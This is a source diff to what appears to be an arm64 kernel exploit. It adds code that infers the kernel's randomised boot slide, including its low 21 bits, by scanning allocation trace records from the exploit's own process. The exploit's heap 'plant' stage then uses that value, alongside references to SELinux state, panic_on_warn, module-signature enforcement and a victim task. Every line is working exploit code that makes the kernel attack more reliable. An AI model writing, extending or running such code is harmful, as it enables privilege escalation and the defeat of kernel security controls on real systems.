@@ -58,6 +58,7 @@
 #include <sys/stat.h>
 
 #include "arm_mode.h"
+#include "slide_scan.h"
 #include "stat_line.h"
 #include "handoff_script.h"
 #include "kbuilds.h"
@@ -124,6 +125,7 @@ static unsigned g_selinux_initialized_off = 2;
 #define STATIC_TIMER_SITE (g_kbuild->static_timer_site)
 #define TIMER_SITE_LOW21 (g_kbuild->timer_site_low21)
 #define COPY_PROCESS_LOW21 (g_kbuild->copy_process_low21)
+#define TIMER_MATCH_MASK 0x1fffffULL
 #define SELINUX_STATE_STATIC (g_kbuild->selinux_state)
 #define PANIC_ON_WARN_STATIC (g_kbuild->panic_on_warn)
 /* kernel.symbols.sig_enforce resolved VA; 0 = absent (skip W1s). */
@@ -508,6 +510,17 @@ static size_t g_gate_len;
 static int g_victim_pref = -1;
 static unsigned long long g_base;
 static unsigned long long g_slide;
+/* Low 21 bits of the boot slide; 0 until the calibration bootstrap finds a
+ * physically misaligned load (docs/analysis/timer-runtime-slide-plan.md). */
+static unsigned long long g_slide_low21;
+
+/* A static call-site low21 as it appears in this boot's trace records: the
+ * arm64 slide (KASLR offset | physical load misalignment) shifts the low 21
+ * bits by slide & 0x1fffff (zero on a 2 MiB-aligned load, the default). */
+static unsigned long long expected_low21(unsigned long long static_low21)
+{
+    return (static_low21 + g_slide_low21) & TIMER_MATCH_MASK;
+}
 static int g_held;
 static int g_fake_stage;
 static unsigned long long g_child_task;
@@ -1212,7 +1225,7 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != TIMER_SITE_LOW21)
+        if ((site & TIMER_MATCH_MASK) != expected_low21(TIMER_SITE_LOW21))
             continue;
         ptr = u64(b, i + 8);
         /*
@@ -1232,6 +1245,67 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
             out[cnt++] = ptr;
     }
     return cnt;
+}
+
+/*
+ * Relaxed candidate scan for the slide bootstrap: no site-low21 filter.
+ * Counts same-pid kmem_cache_alloc records whose object size equals
+ * TIMER_ALLOC and whose call site passes the arm64 slide invariant
+ * (page-aligned delta from STATIC_TIMER_SITE), bucketed by full site.
+ * Returns the number of plausible candidate records; sets *overflow when
+ * more distinct sites appear than buckets.
+ */
+static int scan_slide_candidates(const unsigned char *b, size_t n, int pid,
+                                 struct timer_slide_bucket *buckets,
+                                 int max_buckets, int *n_buckets, int *overflow)
+{
+    int total = 0, nb = 0;
+
+    *n_buckets = 0;
+    *overflow = 0;
+    if (!STATIC_TIMER_SITE)
+        return 0;
+    for (size_t i = 8; i + 40 <= n; i += 4)
+    {
+        unsigned long long site, ptr, slide;
+        int k, found = 0;
+
+        if (u32(b, i - 4) != (unsigned)pid)
+            continue;
+        site = u64(b, i);
+        if (!is_kernel_ptr(site))
+            continue;
+        if (timer_slide_site(STATIC_TIMER_SITE, site, &slide) != 0)
+            continue;
+        ptr = u64(b, i + 8);
+        if (!is_kernel_ptr(ptr))
+            continue;
+        if (u64(b, i + 16) != TIMER_ALLOC &&
+            u64(b, i + 24) != TIMER_ALLOC &&
+            u64(b, i + 32) != TIMER_ALLOC)
+            continue;
+        total++;
+        for (k = 0; k < nb; k++)
+            if (buckets[k].site == site)
+            {
+                buckets[k].count++;
+                found = 1;
+                break;
+            }
+        if (!found)
+        {
+            if (nb < max_buckets)
+            {
+                buckets[nb].site = site;
+                buckets[nb].count = 1;
+                nb++;
+            }
+            else
+                *overflow = 1;
+        }
+    }
+    *n_buckets = nb;
+    return total;
 }
 
 /*
@@ -1289,7 +1363,7 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != COPY_PROCESS_LOW21)
+        if ((site & TIMER_MATCH_MASK) != expected_low21(COPY_PROCESS_LOW21))
             continue;
         ptr = u64(b, i + 8);
         req = u64(b, i + 16);
@@ -1318,6 +1392,7 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
  */
 static void diag_task_scan(const unsigned char *b, size_t n, int pid)
 {
+    const unsigned long long want = expected_low21(COPY_PROCESS_LOW21);
     int shown = 0, hits = 0;
     int low_hits = 0, size_hits = 0;
 
@@ -1339,12 +1414,12 @@ static void diag_task_scan(const unsigned char *b, size_t n, int pid)
             req = u64(b, i + 24);
             alloc = u64(b, i + 32);
         }
-        low = site & 0x1fffffULL;
-        if (low == COPY_PROCESS_LOW21)
+        low = site & TIMER_MATCH_MASK;
+        if (low == want)
             low_hits++;
         if (req >= 4000 && req <= 8192)
             size_hits++;
-        if (low != COPY_PROCESS_LOW21 &&
+        if (low != want &&
             !(req >= 4000 && req <= 8192) &&
             !(alloc >= 4000 && alloc <= 8192))
             continue;
@@ -1353,14 +1428,15 @@ static void diag_task_scan(const unsigned char *b, size_t n, int pid)
         {
             logf("[diag-task] low21=%#llx req=%llu alloc=%llu ptr=%#llx%s%s\n",
                  low, req, alloc, ptr,
-                 low == COPY_PROCESS_LOW21 ? " low-match" : "",
+                 low == want ? " low-match" : "",
                  (req == TASK_ALLOC_BYTES || alloc == TASK_ALLOC_BYTES) ? " size-match" : "");
             shown++;
         }
     }
     logf("[diag-task] pid=%d want_low21=%#llx want_size=%llu shown=%d hits=%d "
-         "low_hits=%d size_hits=%d\n",
-         pid, COPY_PROCESS_LOW21, TASK_ALLOC_BYTES, shown, hits, low_hits, size_hits);
+         "low_hits=%d size_hits=%d slide_low21=%#llx\n",
+         pid, want, TASK_ALLOC_BYTES, shown, hits, low_hits, size_hits,
+         g_slide_low21);
 }
 
 
@@ -1813,7 +1889,7 @@ static void log_trace_file(const char *label, const char *rel)
 static void log_calibration_records(const unsigned char *b, size_t n, int pid,
                                     long raw_bytes, int d0, int d1, int made)
 {
-    const unsigned long long want_site = TIMER_SITE_LOW21;
+    const unsigned long long want_site = expected_low21(TIMER_SITE_LOW21);
     const unsigned long long want_size = TIMER_ALLOC;
     struct sample
     {
@@ -1838,7 +1914,7 @@ static void log_calibration_records(const unsigned char *b, size_t n, int pid,
         req = u64(b, i + 16);
         alloc = u64(b, i + 24);
         third = u64(b, i + 32);
-        low = site & 0x1fffffULL;
+        low = site & TIMER_MATCH_MASK;
         low_ok = low == want_site;
         size_ok = req == want_size || alloc == want_size || third == want_size;
         low_hits += low_ok;
@@ -1857,9 +1933,10 @@ static void log_calibration_records(const unsigned char *b, size_t n, int pid,
         }
     }
     logf("[base] diag raw=%ld d0=%d d1=%d made=%d pid_recs=%d kmem_recs=%d "
-         "low21_hits=%d size_hits=%d both=%d want_low21=%#llx want_size=%llu\n",
+         "low21_hits=%d size_hits=%d both=%d want_low21=%#llx want_size=%llu "
+         "slide_low21=%#llx\n",
          raw_bytes, d0, d1, made, pid_recs, kmem_recs, low_hits, size_hits,
-         both_hits, want_site, want_size);
+         both_hits, want_site, want_size, g_slide_low21);
     for (int k = 0; k < n_sample; k++)
         logf("[base] diag sample low21=%#llx req=%llu alloc=%llu\n",
              sample[k].low, sample[k].req, sample[k].alloc);
@@ -1911,6 +1988,45 @@ static unsigned long long calibrate_base(unsigned char *raw)
 
     {
         c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, NULL);
+        /*
+         * The strict low21 filter above assumes a 2 MiB-aligned boot slide.
+         * On a physically misaligned Image load (arm64 folds the load
+         * misalignment into the slide) it finds nothing: identify the timer
+         * records by pid + object size instead, pick the site by multiplicity
+         * and adopt its slide.  Fail closed when no site clearly wins.
+         */
+        if (c == 0 && STATIC_TIMER_SITE)
+        {
+            struct timer_slide_bucket buckets[TIMER_SLIDE_MAX_BUCKETS];
+            unsigned long long slide = 0;
+            int nb = 0, nvalid = 0, overflow = 0, win = 0, second = 0;
+            enum timer_slide_result sr;
+
+            nvalid = scan_slide_candidates(raw, (size_t)n, me, buckets,
+                                           TIMER_SLIDE_MAX_BUCKETS, &nb,
+                                           &overflow);
+            sr = timer_slide_pick(STATIC_TIMER_SITE, made, buckets, nb,
+                                  overflow, &slide, &win, &second);
+            if (sr == TIMER_SLIDE_OK)
+            {
+                g_slide = slide;
+                g_slide_low21 = slide & TIMER_MATCH_MASK;
+                logf("[base] slide boot=%#llx low21=%#llx site=%#llx "
+                     "count=%d second=%d candidates=%d made=%d\n",
+                     slide, g_slide_low21, STATIC_TIMER_SITE + slide, win,
+                     second, nvalid, made);
+                c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, NULL);
+            }
+            else
+            {
+                logf("[base] slide bootstrap failed: reason=%s buckets=%d "
+                     "candidates=%d made=%d\n",
+                     timer_slide_result_name(sr), nb, nvalid, made);
+                for (int k = 0; k < nb; k++)
+                    logf("[base] slide bucket[%d] site=%#llx count=%d\n",
+                         k, buckets[k].site, buckets[k].count);
+            }
+        }
 
         for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
         {
@@ -4910,6 +5026,18 @@ static void run_plant(unsigned long long target, int tag, int mode,
     pfn = (V - g_base) >> 12;
     slab_pfn = pfn & ~1ULL;
     g_slide = site0 - STATIC_TIMER_SITE;
+    /* Consistency assertion: the site passed the adjusted low21 filter, so the
+     * full slide's low 21 bits must equal the calibrated one. */
+    if ((g_slide & TIMER_MATCH_MASK) != g_slide_low21)
+    {
+        trace_stop();
+        plant_kill_group(T);
+        waitpid(T, NULL, 0);
+        logf("[-] plant%d slide mismatch site=%#llx slide=%#llx low21=%#llx "
+             "want=%#llx\n", tag, site0, g_slide, g_slide & TIMER_MATCH_MASK,
+             g_slide_low21);
+        return;
+    }
 
     {
         size_t off = (size_t)((V & 0x1fff) + g_timer_node_off);
